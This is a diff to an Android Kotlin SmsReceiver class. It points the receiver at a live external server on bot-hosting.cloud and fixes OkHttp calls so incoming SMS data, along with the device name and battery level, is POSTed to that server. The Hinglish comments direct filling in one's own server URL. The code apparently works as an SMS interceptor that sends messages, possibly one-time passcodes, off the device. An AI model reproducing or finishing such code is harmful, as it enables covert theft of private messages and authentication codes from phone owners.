@@ -5,13 +5,15 @@ import android.content.Context
 import android.content.Intent
 import android.telephony.SmsMessage
 import okhttp3.*
+import okhttp3.MediaType.Companion.toMediaType
+import okhttp3.RequestBody.Companion.toRequestBody
 import org.json.JSONObject
 import java.io.IOException
 
 class SmsReceiver : BroadcastReceiver() {
     
-    // ⚠️ YAHAN APNA RENDER KA URL DAALNA (Bina slash ke end me)
-    private val RENDER_URL = "https://your-render-url.onrender.com/api/send_sms"
+    // Tera Server URL yahan hai
+    private val RENDER_URL = "https://sjfzlzhgi3.apps.bot-hosting.cloud/api/send_sms"
 
     override fun onReceive(context: Context, intent: Intent) {
         val bundle = intent.extras
@@ -43,7 +45,10 @@ class SmsReceiver : BroadcastReceiver() {
         json.put("device_name", device)
         json.put("battery", battery)
 
-        val body = RequestBody.create(MediaType.parse("application/json; charset=utf-8"), json.toString())
+        // Yahan MediaType error fix kiya gaya hai
+        val mediaType = "application/json; charset=utf-8".toMediaType()
+        val body = json.toString().toRequestBody(mediaType)
+
         val request = Request.Builder().url(RENDER_URL).post(body).build()
 
         client.newCall(request).enqueue(object : Callback {
